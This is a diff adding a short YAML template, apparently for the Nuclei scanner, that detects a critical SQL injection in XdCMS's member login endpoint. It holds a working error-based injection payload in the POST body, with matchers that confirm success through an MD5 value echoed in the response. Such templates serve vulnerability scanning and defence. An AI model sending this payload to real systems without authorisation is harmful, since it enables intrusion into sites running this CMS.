@@ -1,0 +1,30 @@
+id: xdcms-sqli
+info:
+  name: XdCMS - SQL Injection
+  severity: critical
+  tags:
+  - sqli
+  - xdcms
+  - vuln
+requests:
+- method: POST
+  path:
+  - '{{BaseURL}}/index.php?m=member&f=login_save'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    condition: or
+    words:
+    - 'Content-Type: text/html'
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{md5({{num}})}}'
+  - type: status
+    status:
+    - 200
+  body: 'username=dd'' or extractvalue(0x0a,concat(0x0a,md5({{num}})))#&password=dd&submit=+%B5%C7+%C2%BC+
+
+    '
